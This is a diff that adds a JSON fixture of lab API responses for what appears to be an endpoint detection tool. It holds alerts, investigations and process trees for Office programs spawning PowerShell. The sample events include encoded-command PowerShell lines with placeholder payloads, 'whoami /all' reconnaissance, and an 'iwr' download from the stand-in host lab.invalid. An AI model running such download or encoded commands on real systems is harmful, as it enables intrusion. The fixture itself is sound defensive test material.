@@ -1,0 +1,634 @@
+{
+  "/api/v1/hosts": [
+    {
+      "id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "tenant_id": "tenant-lab",
+      "hostname": "LAB-WIN11-01",
+      "os": "windows",
+      "agent_version": "0.1.0",
+      "last_seen": "2026-12-24T21:13:18.1135037Z"
+    },
+    {
+      "id": "host_29111192239fd12f1c9d35f1c86fc8f2",
+      "tenant_id": "tenant-lab",
+      "hostname": "LAB-IDLE-03",
+      "os": "windows",
+      "agent_version": "0.1.0",
+      "last_seen": "2026-12-24T21:13:18.1094998Z"
+    },
+    {
+      "id": "host_2cd2f395ecac37bda9ca42e655421f03",
+      "tenant_id": "tenant-lab",
+      "hostname": "LAB-WIN11-02",
+      "os": "windows",
+      "agent_version": "0.1.0",
+      "last_seen": "2026-12-24T21:13:18.1135037Z"
+    }
+  ],
+  "/api/v1/alerts": [
+    {
+      "id": "alert_154c22cfef7ab75e545f862ee758f9f9",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "rule_id": "SENT-EXEC-002",
+      "rule_name": "Office Spawns PowerShell Download Command",
+      "severity": "high",
+      "created_at": "2026-12-24T21:13:18.1135037Z",
+      "matched_conditions": [
+        "event_type=process_start",
+        "parent.name=EXCEL.EXE",
+        "process.name=pwsh.exe",
+        "process.command_line|contains_word=iwr"
+      ],
+      "evidence_event_ids": [
+        "evt-a-pwsh"
+      ],
+      "investigation_id": "inv_154c22cfef7ab75e545f862ee758f9f9"
+    },
+    {
+      "id": "alert_45936796b718afb5cc5000a803662cc8",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_2cd2f395ecac37bda9ca42e655421f03",
+      "rule_id": "SENT-EXEC-001",
+      "rule_name": "Office Spawns Suspicious PowerShell",
+      "severity": "high",
+      "created_at": "2026-12-24T21:13:18.1135037Z",
+      "matched_conditions": [
+        "event_type=process_start",
+        "parent.name=OUTLOOK.EXE",
+        "process.name=powershell.exe",
+        "process.command_line|powershell_parameter=EncodedCommand (written as \"-ec\")"
+      ],
+      "evidence_event_ids": [
+        "evt-b-powershell"
+      ],
+      "investigation_id": "inv_45936796b718afb5cc5000a803662cc8"
+    },
+    {
+      "id": "alert_689abc2304c9a97ff05b6f410f495e0d",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "rule_id": "SENT-EXEC-001",
+      "rule_name": "Office Spawns Suspicious PowerShell",
+      "severity": "high",
+      "created_at": "2026-12-24T21:13:18.1115018Z",
+      "matched_conditions": [
+        "event_type=process_start",
+        "parent.name=WINWORD.EXE",
+        "process.name=powershell.exe",
+        "process.command_line|contains_word=-encodedcommand",
+        "process.command_line|powershell_parameter=EncodedCommand (written as \"-EncodedCommand\")"
+      ],
+      "evidence_event_ids": [
+        "evt-a-powershell"
+      ],
+      "investigation_id": "inv_689abc2304c9a97ff05b6f410f495e0d"
+    }
+  ],
+  "/api/v1/investigations": [
+    {
+      "id": "inv_154c22cfef7ab75e545f862ee758f9f9",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "severity": "high",
+      "status": "open",
+      "created_at": "2026-12-24T21:13:18.1135037Z",
+      "evidence_event_ids": [
+        "evt-a-pwsh"
+      ]
+    },
+    {
+      "id": "inv_45936796b718afb5cc5000a803662cc8",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_2cd2f395ecac37bda9ca42e655421f03",
+      "severity": "high",
+      "status": "open",
+      "created_at": "2026-12-24T21:13:18.1135037Z",
+      "evidence_event_ids": [
+        "evt-b-powershell"
+      ]
+    },
+    {
+      "id": "inv_689abc2304c9a97ff05b6f410f495e0d",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "severity": "high",
+      "status": "open",
+      "created_at": "2026-12-24T21:13:18.1115018Z",
+      "evidence_event_ids": [
+        "evt-a-powershell"
+      ]
+    }
+  ],
+  "/api/v1/hosts/host_1d479ba2907b0e0d3d92bc6488c6d60d/events": [
+    {
+      "id": "evt-a-word",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:40:05Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_3012_1786282805000",
+        "pid": 3012,
+        "start_time_unix_ms": 1786282805000,
+        "name": "WINWORD.EXE",
+        "path": "C:\\Lab\\WINWORD.EXE",
+        "command_line": "WINWORD.EXE invoice.docm"
+      },
+      "parent": {
+        "entity_id": "proc_900_1786282800000",
+        "pid": 900,
+        "start_time_unix_ms": 1786282800000,
+        "name": "explorer.exe"
+      },
+      "user": {
+        "name": "LAB\\analyst"
+      },
+      "raw": {
+        "pid": 3012,
+        "name": "WINWORD.EXE"
+      }
+    },
+    {
+      "id": "evt-a-powershell",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:40:09Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_4821_1786282809000",
+        "pid": 4821,
+        "start_time_unix_ms": 1786282809000,
+        "name": "powershell.exe",
+        "path": "C:\\Lab\\powershell.exe",
+        "command_line": "powershell.exe -EncodedCommand AAA="
+      },
+      "parent": {
+        "entity_id": "proc_3012_1786282805000",
+        "pid": 3012,
+        "start_time_unix_ms": 1786282805000,
+        "name": "WINWORD.EXE"
+      },
+      "user": {
+        "name": "LAB\\analyst"
+      },
+      "raw": {
+        "pid": 4821,
+        "name": "powershell.exe"
+      }
+    },
+    {
+      "id": "evt-a-whoami",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:40:11Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_5100_1786282811000",
+        "pid": 5100,
+        "start_time_unix_ms": 1786282811000,
+        "name": "whoami.exe",
+        "path": "C:\\Lab\\whoami.exe",
+        "command_line": "whoami.exe /all"
+      },
+      "parent": {
+        "entity_id": "proc_4821_1786282809000",
+        "pid": 4821,
+        "start_time_unix_ms": 1786282809000,
+        "name": "powershell.exe"
+      },
+      "user": {
+        "name": "LAB\\analyst"
+      },
+      "raw": {
+        "pid": 5100,
+        "name": "whoami.exe"
+      }
+    },
+    {
+      "id": "evt-a-notepad",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:40:12Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_6000_1786282812000",
+        "pid": 6000,
+        "start_time_unix_ms": 1786282812000,
+        "name": "notepad.exe",
+        "path": "C:\\Lab\\notepad.exe",
+        "command_line": "notepad.exe"
+      },
+      "parent": {
+        "entity_id": "proc_900_1786282800000",
+        "pid": 900,
+        "start_time_unix_ms": 1786282800000,
+        "name": "explorer.exe"
+      },
+      "user": {
+        "name": "LAB\\analyst"
+      },
+      "raw": {
+        "pid": 6000,
+        "name": "notepad.exe"
+      }
+    },
+    {
+      "id": "evt-a-pwsh",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:41:00Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_7000_1786282860000",
+        "pid": 7000,
+        "start_time_unix_ms": 1786282860000,
+        "name": "pwsh.exe",
+        "path": "C:\\Lab\\pwsh.exe",
+        "command_line": "pwsh.exe -c \"iwr http://lab.invalid/a\""
+      },
+      "parent": {
+        "entity_id": "proc_6900_1786282850000",
+        "pid": 6900,
+        "start_time_unix_ms": 1786282850000,
+        "name": "EXCEL.EXE"
+      },
+      "user": {
+        "name": "LAB\\analyst"
+      },
+      "raw": {
+        "pid": 7000,
+        "name": "pwsh.exe"
+      }
+    }
+  ],
+  "/api/v1/hosts/host_2cd2f395ecac37bda9ca42e655421f03/events": [
+    {
+      "id": "evt-b-powershell",
+      "tenant_id": "tenant-lab",
+      "host_id": "host_2cd2f395ecac37bda9ca42e655421f03",
+      "event_type": "process_start",
+      "timestamp": "2026-08-09T13:40:21Z",
+      "source": "sentinel-agent/process",
+      "schema_version": "1.0.0",
+      "process": {
+        "entity_id": "proc_2300_1786282821000",
+        "pid": 2300,
+        "start_time_unix_ms": 1786282821000,
+        "name": "powershell.exe",
+        "path": "C:\\Lab\\powershell.exe",
+        "command_line": "powershell.exe -ec BBB="
+      },
+      "parent": {
+        "entity_id": "proc_2200_1786282820000",
+        "pid": 2200,
+        "start_time_unix_ms": 1786282820000,
+        "name": "OUTLOOK.EXE"
+      },
+      "user": {
+        "name": "LAB\\second"
+      },
+      "raw": {
+        "pid": 2300,
+        "name": "powershell.exe"
+      }
+    }
+  ],
+  "/api/v1/hosts/host_29111192239fd12f1c9d35f1c86fc8f2/events": [],
+  "/api/v1/investigations/inv_154c22cfef7ab75e545f862ee758f9f9": {
+    "id": "inv_154c22cfef7ab75e545f862ee758f9f9",
+    "tenant_id": "tenant-lab",
+    "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+    "severity": "high",
+    "status": "open",
+    "created_at": "2026-12-24T21:13:18.1135037Z",
+    "evidence_event_ids": [
+      "evt-a-pwsh"
+    ],
+    "timeline": [
+      {
+        "id": "evt-a-pwsh",
+        "tenant_id": "tenant-lab",
+        "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+        "event_type": "process_start",
+        "timestamp": "2026-08-09T13:41:00Z",
+        "source": "sentinel-agent/process",
+        "schema_version": "1.0.0",
+        "process": {
+          "entity_id": "proc_7000_1786282860000",
+          "pid": 7000,
+          "start_time_unix_ms": 1786282860000,
+          "name": "pwsh.exe",
+          "path": "C:\\Lab\\pwsh.exe",
+          "command_line": "pwsh.exe -c \"iwr http://lab.invalid/a\""
+        },
+        "parent": {
+          "entity_id": "proc_6900_1786282850000",
+          "pid": 6900,
+          "start_time_unix_ms": 1786282850000,
+          "name": "EXCEL.EXE"
+        },
+        "user": {
+          "name": "LAB\\analyst"
+        },
+        "raw": {
+          "pid": 7000,
+          "name": "pwsh.exe"
+        },
+        "role": "evidence"
+      }
+    ],
+    "process_tree": [
+      {
+        "process": {
+          "entity_id": "proc_6900_1786282850000",
+          "pid": 6900,
+          "start_time_unix_ms": 1786282850000,
+          "name": "EXCEL.EXE"
+        },
+        "role": "ancestor",
+        "observed": false,
+        "children": [
+          {
+            "process": {
+              "entity_id": "proc_7000_1786282860000",
+              "pid": 7000,
+              "start_time_unix_ms": 1786282860000,
+              "name": "pwsh.exe",
+              "path": "C:\\Lab\\pwsh.exe",
+              "command_line": "pwsh.exe -c \"iwr http://lab.invalid/a\""
+            },
+            "role": "evidence",
+            "observed": true,
+            "event_id": "evt-a-pwsh",
+            "children": []
+          }
+        ]
+      }
+    ],
+    "context": {
+      "max_ancestors": 16,
+      "max_descendant_depth": 8,
+      "max_descendants": 200,
+      "truncated": false
+    }
+  },
+  "/api/v1/investigations/inv_45936796b718afb5cc5000a803662cc8": {
+    "id": "inv_45936796b718afb5cc5000a803662cc8",
+    "tenant_id": "tenant-lab",
+    "host_id": "host_2cd2f395ecac37bda9ca42e655421f03",
+    "severity": "high",
+    "status": "open",
+    "created_at": "2026-12-24T21:13:18.1135037Z",
+    "evidence_event_ids": [
+      "evt-b-powershell"
+    ],
+    "timeline": [
+      {
+        "id": "evt-b-powershell",
+        "tenant_id": "tenant-lab",
+        "host_id": "host_2cd2f395ecac37bda9ca42e655421f03",
+        "event_type": "process_start",
+        "timestamp": "2026-08-09T13:40:21Z",
+        "source": "sentinel-agent/process",
+        "schema_version": "1.0.0",
+        "process": {
+          "entity_id": "proc_2300_1786282821000",
+          "pid": 2300,
+          "start_time_unix_ms": 1786282821000,
+          "name": "powershell.exe",
+          "path": "C:\\Lab\\powershell.exe",
+          "command_line": "powershell.exe -ec BBB="
+        },
+        "parent": {
+          "entity_id": "proc_2200_1786282820000",
+          "pid": 2200,
+          "start_time_unix_ms": 1786282820000,
+          "name": "OUTLOOK.EXE"
+        },
+        "user": {
+          "name": "LAB\\second"
+        },
+        "raw": {
+          "pid": 2300,
+          "name": "powershell.exe"
+        },
+        "role": "evidence"
+      }
+    ],
+    "process_tree": [
+      {
+        "process": {
+          "entity_id": "proc_2200_1786282820000",
+          "pid": 2200,
+          "start_time_unix_ms": 1786282820000,
+          "name": "OUTLOOK.EXE"
+        },
+        "role": "ancestor",
+        "observed": false,
+        "children": [
+          {
+            "process": {
+              "entity_id": "proc_2300_1786282821000",
+              "pid": 2300,
+              "start_time_unix_ms": 1786282821000,
+              "name": "powershell.exe",
+              "path": "C:\\Lab\\powershell.exe",
+              "command_line": "powershell.exe -ec BBB="
+            },
+            "role": "evidence",
+            "observed": true,
+            "event_id": "evt-b-powershell",
+            "children": []
+          }
+        ]
+      }
+    ],
+    "context": {
+      "max_ancestors": 16,
+      "max_descendant_depth": 8,
+      "max_descendants": 200,
+      "truncated": false
+    }
+  },
+  "/api/v1/investigations/inv_689abc2304c9a97ff05b6f410f495e0d": {
+    "id": "inv_689abc2304c9a97ff05b6f410f495e0d",
+    "tenant_id": "tenant-lab",
+    "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+    "severity": "high",
+    "status": "open",
+    "created_at": "2026-12-24T21:13:18.1115018Z",
+    "evidence_event_ids": [
+      "evt-a-powershell"
+    ],
+    "timeline": [
+      {
+        "id": "evt-a-word",
+        "tenant_id": "tenant-lab",
+        "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+        "event_type": "process_start",
+        "timestamp": "2026-08-09T13:40:05Z",
+        "source": "sentinel-agent/process",
+        "schema_version": "1.0.0",
+        "process": {
+          "entity_id": "proc_3012_1786282805000",
+          "pid": 3012,
+          "start_time_unix_ms": 1786282805000,
+          "name": "WINWORD.EXE",
+          "path": "C:\\Lab\\WINWORD.EXE",
+          "command_line": "WINWORD.EXE invoice.docm"
+        },
+        "parent": {
+          "entity_id": "proc_900_1786282800000",
+          "pid": 900,
+          "start_time_unix_ms": 1786282800000,
+          "name": "explorer.exe"
+        },
+        "user": {
+          "name": "LAB\\analyst"
+        },
+        "raw": {
+          "pid": 3012,
+          "name": "WINWORD.EXE"
+        },
+        "role": "ancestor"
+      },
+      {
+        "id": "evt-a-powershell",
+        "tenant_id": "tenant-lab",
+        "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+        "event_type": "process_start",
+        "timestamp": "2026-08-09T13:40:09Z",
+        "source": "sentinel-agent/process",
+        "schema_version": "1.0.0",
+        "process": {
+          "entity_id": "proc_4821_1786282809000",
+          "pid": 4821,
+          "start_time_unix_ms": 1786282809000,
+          "name": "powershell.exe",
+          "path": "C:\\Lab\\powershell.exe",
+          "command_line": "powershell.exe -EncodedCommand AAA="
+        },
+        "parent": {
+          "entity_id": "proc_3012_1786282805000",
+          "pid": 3012,
+          "start_time_unix_ms": 1786282805000,
+          "name": "WINWORD.EXE"
+        },
+        "user": {
+          "name": "LAB\\analyst"
+        },
+        "raw": {
+          "pid": 4821,
+          "name": "powershell.exe"
+        },
+        "role": "evidence"
+      },
+      {
+        "id": "evt-a-whoami",
+        "tenant_id": "tenant-lab",
+        "host_id": "host_1d479ba2907b0e0d3d92bc6488c6d60d",
+        "event_type": "process_start",
+        "timestamp": "2026-08-09T13:40:11Z",
+        "source": "sentinel-agent/process",
+        "schema_version": "1.0.0",
+        "process": {
+          "entity_id": "proc_5100_1786282811000",
+          "pid": 5100,
+          "start_time_unix_ms": 1786282811000,
+          "name": "whoami.exe",
+          "path": "C:\\Lab\\whoami.exe",
+          "command_line": "whoami.exe /all"
+        },
+        "parent": {
+          "entity_id": "proc_4821_1786282809000",
+          "pid": 4821,
+          "start_time_unix_ms": 1786282809000,
+          "name": "powershell.exe"
+        },
+        "user": {
+          "name": "LAB\\analyst"
+        },
+        "raw": {
+          "pid": 5100,
+          "name": "whoami.exe"
+        },
+        "role": "descendant"
+      }
+    ],
+    "process_tree": [
+      {
+        "process": {
+          "entity_id": "proc_900_1786282800000",
+          "pid": 900,
+          "start_time_unix_ms": 1786282800000,
+          "name": "explorer.exe"
+        },
+        "role": "ancestor",
+        "observed": false,
+        "children": [
+          {
+            "process": {
+              "entity_id": "proc_3012_1786282805000",
+              "pid": 3012,
+              "start_time_unix_ms": 1786282805000,
+              "name": "WINWORD.EXE",
+              "path": "C:\\Lab\\WINWORD.EXE",
+              "command_line": "WINWORD.EXE invoice.docm"
+            },
+            "role": "ancestor",
+            "observed": true,
+            "event_id": "evt-a-word",
+            "children": [
+              {
+                "process": {
+                  "entity_id": "proc_4821_1786282809000",
+                  "pid": 4821,
+                  "start_time_unix_ms": 1786282809000,
+                  "name": "powershell.exe",
+                  "path": "C:\\Lab\\powershell.exe",
+                  "command_line": "powershell.exe -EncodedCommand AAA="
+                },
+                "role": "evidence",
+                "observed": true,
+                "event_id": "evt-a-powershell",
+                "children": [
+                  {
+                    "process": {
+                      "entity_id": "proc_5100_1786282811000",
+                      "pid": 5100,
+                      "start_time_unix_ms": 1786282811000,
+                      "name": "whoami.exe",
+                      "path": "C:\\Lab\\whoami.exe",
+                      "command_line": "whoami.exe /all"
+                    },
+                    "role": "descendant",
+                    "observed": true,
+                    "event_id": "evt-a-whoami",
+                    "children": []
+                  }
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    ],
+    "context": {
+      "max_ancestors": 16,
+      "max_descendant_depth": 8,
+      "max_descendants": 200,
+      "truncated": false
+    }
+  }
+}
